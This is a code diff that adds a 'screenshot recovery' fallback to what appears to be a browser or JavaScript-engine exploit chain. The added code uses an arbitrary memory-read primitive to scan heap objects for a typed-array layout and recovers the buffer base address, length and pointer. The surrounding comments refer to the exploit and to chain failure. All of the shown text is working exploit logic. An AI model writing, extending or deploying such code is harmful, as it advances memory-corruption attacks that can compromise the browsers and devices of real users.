@@ -333,6 +333,44 @@ function run(){
           }
         }
       }
+      /* Screenshot recovery: if mcl/primary layout misses, scan CF, JS cells,
+         and q1 itself for a view layout before declaring chain failure. */
+      if(bufferPtr===0n){
+        var extraRoots=[q1,ff,weakP,cssFace,mcl,hit.acc,cellA,cellB];
+        var extraSeen={};
+        for(var er=0;er<extraRoots.length&&bufferPtr===0n;er++){
+          var eroot=extraRoots[er];
+          if(!isHeap(eroot)||extraSeen[""+eroot]) continue;
+          extraSeen[""+eroot]=1;
+          var erd=readMem(eroot,0x180);
+          for(var eo=0;eo<48&&bufferPtr===0n;eo++){
+            var ep=pq(erd,eo);
+            if(!isHeap(ep)||extraSeen[""+ep]) continue;
+            extraSeen[""+ep]=1;
+            var epd=readMem(ep,0x180);
+            for(var eo2=0;eo2<48&&bufferPtr===0n;eo2++){
+              var evp=pq(epd,eo2);
+              if(!isHeap(evp)||extraSeen[""+evp]) continue;
+              extraSeen[""+evp]=1;
+              var evd=readMem(evp,0x40);
+              var eLayouts=[[2,3,4],[1,2,3],[4,5,6],[3,4,5],[6,7,8]];
+              for(var el=0;el<eLayouts.length&&bufferPtr===0n;el++){
+                var ebl=pq(evd,eLayouts[el][0]);
+                var eba=pq(evd,eLayouts[el][1]);
+                var ebp=pq(evd,eLayouts[el][2]);
+                if(!isHeap(eba)||!isHeap(ebp)||ebl<0x1000n||ebl>0x100000000n) continue;
+                var ebh=readMem(ebp,128);
+                var efb=false, efl=false;
+                for(var ei=0;ei<16;ei++){ var ebv=pq(ebh,ei); if(ebv===eba) efb=true; if(ebv===ebl) efl=true; }
+                if(efb && (efl || ebl===0x8000n)){
+                  viewPtr=evp;baseAddr=eba;byteLen=ebl;bufferPtr=ebp;cfpFound=ep;
+                  plog("X1408S-CHAIN-SCREENSHOT","root="+eo+" layout="+el);
+                }
+              }
+            }
+          }
+        }
+      }
       /* Deterministic fallback: scan view layouts already observed by the
          exploit, then validate base/length/buffer consistency. */
       if(bufferPtr===0n){
